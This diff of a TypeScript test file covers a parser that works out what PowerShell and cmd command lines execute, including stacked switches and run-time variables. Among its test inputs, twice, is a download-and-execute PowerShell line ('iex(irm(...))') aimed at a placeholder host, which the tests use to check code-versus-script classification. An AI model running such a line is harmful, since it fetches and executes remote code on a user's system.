@@ -160,12 +160,8 @@ describe('powershellProgram: what PowerShell runs', () => {
     ['-?', 'none'],
     // The code switch with nothing after it.
     ['-Command', 'code <end>'],
-    // A word built at run time: the value of a switch, or the script.
+    // A word built at run time as the value of a switch is only that value.
     ['-WindowStyle $X -Command CODE', 'code CODE'],
-    ['$X', 'script $X'],
-    ['-NoProfile $X', 'script $X'],
-    ['$X -c Release', 'script $X'],
-    ['-NoProfile $X -Command x', 'script $X'],
   ])('both: %s', (line, want) => {
     expect(read('powershell', line)).toBe(want);
     expect(read('pwsh', line)).toBe(want);
@@ -194,6 +190,19 @@ describe('powershellProgram: what PowerShell runs', () => {
     ['-i Text -c CODE', 'code CODE'],
     ['-PSConsoleFile x.psc1 -Command CODE', 'code CODE'],
     ['-Version', 'none'],
+    // Only a path is a script: code can end in `.ps1` too.
+    ['C:\\proj\\build.ps1', 'script C:\\proj\\build.ps1'],
+    ['~/tools/run-all.ps1 -c x', 'script ~/tools/run-all.ps1'],
+    ["iex(irm('https://example.test/go'));x.ps1", "code iex(irm('https://example.test/go'));x.ps1"],
+    ['a.ps1;b.ps1', 'code a.ps1;b.ps1'],
+    ['a|b.ps1', 'code a|b.ps1'],
+    ['&x.ps1', 'code &x.ps1'],
+    ['$(x).ps1', 'code $(x).ps1'],
+    // A word built at run time where the command stands is code.
+    ['$X', 'code $X'],
+    ['-NoProfile $X', 'code $X'],
+    ['$X -c Release', 'code $X'],
+    ['-NoProfile $X -Command x', 'code $X'],
   ])('powershell: %s', (line, want) => {
     expect(read('powershell', line)).toBe(want);
     expect(read('PowerShell.exe', line)).toBe(want);
@@ -216,6 +225,15 @@ describe('powershellProgram: what PowerShell runs', () => {
     ['-Scope src', 'script -Scope'],
     ['-FutureSwitch value -Command CODE', 'code CODE'],
     ['-FutureSwitch -c CODE', 'code CODE'],
+    // A word built at run time where the file stands is the script.
+    ['$X', 'script $X'],
+    ['-NoProfile $X', 'script $X'],
+    ['$X -c Release', 'script $X'],
+    ['-NoProfile $X -Command x', 'script $X'],
+    [
+      "iex(irm('https://example.test/go'));x.ps1",
+      "script iex(irm('https://example.test/go'));x.ps1",
+    ],
   ])('pwsh: %s', (line, want) => {
     expect(read('pwsh', line)).toBe(want);
   });
@@ -226,6 +244,16 @@ describe('powershellProgram: what PowerShell runs', () => {
     for (const name of ['powershell_ise', 'pwsh-preview', 'posh', 'sh', '']) {
       expect(isPowerShell(name)).toBe(false);
     }
+  });
+});
+
+describe('cmdCommandWords: a long switch word is read once', () => {
+  it('grows in line with the word', () => {
+    const word = '/a'.repeat(200_000);
+    const t0 = performance.now();
+    expect(cmdCommandWords([word, '/c', 'dir'])).toEqual(['dir']);
+    expect(cmdCommandWords([word + 'x'])).toBeNull();
+    expect(performance.now() - t0).toBeLessThan(2000);
   });
 });
 
@@ -243,13 +271,40 @@ describe('cmdCommandWords: the words `cmd /c` runs', () => {
     [['//c', 'dir'], ['dir']],
     [['/c', 'a b'], ['a b']],
     [['/c', null], [null]],
+    // Switches written onto each other, and a command written onto the switch.
+    [['/d/s/c', 'dir'], ['dir']],
+    [
+      ['/q/c', 'dir', '/b'],
+      ['dir', '/b'],
+    ],
+    [['/e:on/v:on/c', 'dir'], ['dir']],
+    [['//d/s/c', 'dir'], ['dir']],
+    [['/cdir'], ['dir']],
+    [
+      ['/cdir', '/b'],
+      ['dir', '/b'],
+    ],
+    [
+      ['/d', '/kpowershell', '-c', 'x'],
+      ['powershell', '-c', 'x'],
+    ],
+    [['/r', 'dir'], ['dir']],
   ])('%j', (args, want) => {
     expect(cmdCommandWords(args)).toEqual(want);
   });
-  it.each([[[]], [['dir']], [['/d']], [['/c']], [[null, '/c', 'dir']], [['x', '/c', 'dir']]])(
-    'runs nothing readable: %j',
-    (args) => {
-      expect(cmdCommandWords(args as (string | null)[])).toBeNull();
-    }
-  );
+  it.each([
+    [[]],
+    [['dir']],
+    [['/d']],
+    [['/c']],
+    [['/d/s']],
+    [['/d/c']],
+    [['']],
+    [['/dev/null', '/c', 'dir']],
+    [['/d-x', '/c', 'dir']],
+    [[null, '/c', 'dir']],
+    [['x', '/c', 'dir']],
+  ])('runs nothing readable: %j', (args) => {
+    expect(cmdCommandWords(args as (string | null)[])).toBeNull();
+  });
 });
